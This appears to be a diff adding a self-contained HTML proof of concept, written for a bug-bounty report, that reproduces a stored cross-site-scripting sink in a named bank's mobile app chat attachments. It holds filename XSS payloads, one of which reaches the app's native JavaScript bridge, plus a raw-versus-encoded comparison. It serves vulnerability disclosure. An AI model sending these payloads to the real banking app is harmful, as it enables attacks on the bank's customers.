@@ -1,0 +1,184 @@
+<!DOCTYPE html>
+<!--
+  Standalone browser reproduction of the Bank Van Breda / Bank J. Van Breda mobile
+  client's HTMLHelper.GetHTMLChatAttachmentSource sink, for the triager-requested
+  PoC on report BANKVANBREDA-2DR5X96O.
+
+  This is a single self-contained HTML file. No build, no install, no network —
+  open it in any browser (double-click, or `xdg-open` / `open`), pick a payload,
+  press "RAW" to see the stored-XSS sink fire, press "ENCODES" to see the same
+  payload render as inert text.
+
+  Android WebView is Chromium; the raw-interpolation sink behaves identically in
+  any Chromium browser. This file demonstrates the sink mechanics in a zero-setup
+  companion to the APK — the APK additionally demonstrates it in the app's actual
+  WebView configuration (jsBridge native interface, allowFileAccess*, etc. — see
+  pov/EXTRACTED-webview-config.md).
+
+  Ported from:
+    BVB.EOS.OnlineBanking.UI.Mobile.Model/HTMLHelper.cs
+      - constant HTMLPrefix (line 110) — the invokeCSCode/invokeCSharpAction shim
+      - method GetHTMLChatAttachmentSource — return statement at line 904 of the
+        full file, or line 67 of the committed evidence snippet at
+        vm-results/03-xss-escalation-evidence/HTMLHelper_GetHTMLChatAttachmentSource.cs
+-->
+<html lang="en">
+<head>
+  <meta charset="utf-8"/>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>BVB filename-XSS sink demo (research)</title>
+  <style>
+    body { font-family: Arial, Helvetica, sans-serif; margin: 1rem; max-width: 900px; }
+    h1 { font-size: 1.2rem; }
+    p.sub { color: #555; font-size: .9rem; }
+    .controls { background: #f7f7f7; border: 1px solid #ddd; padding: .75rem; border-radius: 6px; margin-bottom: 1rem; }
+    .controls label { display: block; margin-top: .4rem; font-size: .85rem; color: #333; }
+    .controls select, .controls input { width: 100%; padding: .35rem; font-family: ui-monospace, Menlo, Consolas, monospace; font-size: .85rem; }
+    .btns { display: flex; gap: .5rem; margin-top: .6rem; }
+    .btns button { flex: 1; padding: .6rem; font-size: .9rem; cursor: pointer; }
+    .btns button.raw { background: #ffeced; border: 1px solid #c66; }
+    .btns button.enc { background: #edfff0; border: 1px solid #6c6; }
+    .label { font-size: .85rem; color: #666; margin-top: 1rem; }
+    .sink-output { border: 1px solid #ccc; min-height: 3rem; padding: .75rem; border-radius: 6px; background: #fff; }
+    .sink-output .download-link { display: block; padding: .5rem; border: 1px solid #ddd; border-radius: 6px; text-decoration: none; color: #222; }
+    .sink-output .download-link .icon.download { display: inline-block; width: 1rem; height: 1rem; background: #888; vertical-align: middle; margin-right: .5rem; }
+    pre.html-preview { background: #f4f4f4; padding: .5rem; border-radius: 6px; font-size: .78rem; overflow-x: auto; white-space: pre-wrap; word-break: break-all; }
+    .log { background: #111; color: #0f0; font-family: ui-monospace, monospace; font-size: .75rem; padding: .5rem; border-radius: 6px; min-height: 2rem; margin-top: .6rem; }
+    .warning { background: #fffae6; border-left: 4px solid #e2b800; padding: .5rem .75rem; font-size: .85rem; margin-bottom: 1rem; }
+  </style>
+</head>
+<body>
+
+<h1>Bank Van Breda — filename-XSS sink reproduction (research)</h1>
+<p class="sub">
+  Mirrors <code>HTMLHelper.GetHTMLChatAttachmentSource</code> (decompiled source:
+  <code>HTMLHelper.cs:904</code>). <b>RAW</b> interpolates the filename verbatim —
+  the real app's behaviour. <b>ENCODES</b> HTML-encodes it first — the behaviour
+  the server could implement to mitigate the sink.
+</p>
+
+<div class="warning">
+  This file does not contact any network host. Everything runs in-page. Payloads
+  are confined to this document; alerts fire inside this browser tab only.
+</div>
+
+<div class="controls">
+  <label for="payload">Preset payload:</label>
+  <select id="payload"></select>
+
+  <label for="filename">Or type a custom filename:</label>
+  <input id="filename" type="text" value=""/>
+
+  <div class="btns">
+    <button class="raw" id="btn-raw">Server returns RAW (real app behaviour)</button>
+    <button class="enc" id="btn-enc">Server ENCODES (hypothetical fix)</button>
+  </div>
+</div>
+
+<div class="label">WebView-equivalent render (<code>innerHTML</code> assignment of
+the string <code>HTMLHelper.cs:904</code> would return):</div>
+<div id="sink" class="sink-output"><em>(press a button)</em></div>
+
+<div class="label">Exact HTML string being injected:</div>
+<pre id="html-preview" class="html-preview">(press a button)</pre>
+
+<div class="label">Native-bridge shim call log (what the real app's
+<code>jsBridge.invokeAction(data)</code> would receive):</div>
+<pre id="log" class="log"></pre>
+
+<script>
+  // Payloads mirror app/src/main/assets/payloads.json in the Android project.
+  const PAYLOADS = [
+    {label: "classic-img-onerror",     fileName: "<img src=x onerror=alert('poc-filename-xss')>.pdf"},
+    {label: "script-tag",              fileName: "<script>alert('poc-script')<\/script>.pdf"},
+    {label: "native-bridge-reach",     fileName: "<img src=x onerror=invokeCSCode('poc-native-reach')>.pdf"},
+    {label: "svg-onload",              fileName: "<svg/onload=alert('poc-svg')>.pdf"},
+  ];
+
+  /* Native-bridge shim: the real app injects these functions in every WebView page
+     via the HTMLPrefix constant at HTMLHelper.cs:110.
+     The call chain is:
+       invokeCSCode -> invokeCSharpAction -> jsBridge.invokeAction
+     In Android, jsBridge.invokeAction is a @JavascriptInterface-bound method of
+     the JsBridge class (JsBridge.cs:20-22). Here we stub jsBridge with an object
+     whose invokeAction method writes to the on-page log, so a payload that calls
+     invokeCSCode('…') produces the same evidence-trace the APK produces in
+     Logcat under tag BVB-REPRO-BRIDGE. */
+  const jsBridge = {
+    invokeAction: function (data) {
+      const log = document.getElementById('log');
+      log.textContent += '[' + new Date().toISOString() + '] ' +
+                         'jsBridge.invokeAction fired: ' + data + '\n';
+    }
+  };
+  function invokeCSCode(data)       { invokeCSharpAction(data); }
+  function invokeCSharpAction(data) { jsBridge.invokeAction(data); }
+
+  function randomGuid() {
+    // Lazy Guid-ish; the real app sends a server-assigned Guid, non-injectable.
+    return 'xxxxxxxx-xxxx-4xxx-yxxx-xxxxxxxxxxxx'.replace(/[xy]/g, function (c) {
+      const r = Math.random() * 16 | 0;
+      return (c === 'x' ? r : (r & 0x3 | 0x8)).toString(16);
+    });
+  }
+
+  function htmlEncode(s) {
+    return s
+      .replace(/&/g, '&amp;')
+      .replace(/</g, '&lt;')
+      .replace(/>/g, '&gt;')
+      .replace(/"/g, '&quot;')
+      .replace(/'/g, '&#39;');
+  }
+
+  /* Ported from HTMLHelper.cs:904:
+       return $"<a class=\"download-link\" href=\"javascript:invokeCSCode('att#{att.AttachmentID.ToString()}')\">" +
+              "<em><div class=\"icon download\"><!-- DL icon --></div></em>" +
+              "<div>{att.FileName}</div>{text}</a>";
+     {att.FileName} interpolated RAW — no HtmlEncode. */
+  function getHtmlChatAttachmentSource(att) {
+    return '<a class="download-link" href="javascript:invokeCSCode(\'att#' + att.attachmentId + '\')">' +
+           '<em><div class="icon download"><!-- DL icon --></div></em>' +
+           '<div>' + att.fileName + '</div></a>';
+  }
+
+  /* Control — not present in the real app. */
+  function getHtmlChatAttachmentSourceServerEncoded(att) {
+    return '<a class="download-link" href="javascript:invokeCSCode(\'att#' + att.attachmentId + '\')">' +
+           '<em><div class="icon download"><!-- DL icon --></div></em>' +
+           '<div>' + htmlEncode(att.fileName) + '</div></a>';
+  }
+
+  function currentAtt() {
+    return {attachmentId: randomGuid(), fileName: document.getElementById('filename').value};
+  }
+  function render(html) {
+    document.getElementById('sink').innerHTML = html;
+    document.getElementById('html-preview').textContent = html;
+  }
+
+  document.getElementById('btn-raw').addEventListener('click', function () {
+    render(getHtmlChatAttachmentSource(currentAtt()));
+  });
+  document.getElementById('btn-enc').addEventListener('click', function () {
+    render(getHtmlChatAttachmentSourceServerEncoded(currentAtt()));
+  });
+
+  // Populate the dropdown.
+  (function init() {
+    const sel = document.getElementById('payload');
+    PAYLOADS.forEach(function (p, i) {
+      const o = document.createElement('option');
+      o.value = String(i);
+      o.textContent = p.label;
+      sel.appendChild(o);
+    });
+    sel.addEventListener('change', function () {
+      document.getElementById('filename').value = PAYLOADS[parseInt(sel.value, 10)].fileName;
+    });
+    document.getElementById('filename').value = PAYLOADS[0].fileName;
+  })();
+</script>
+
+</body>
+</html>
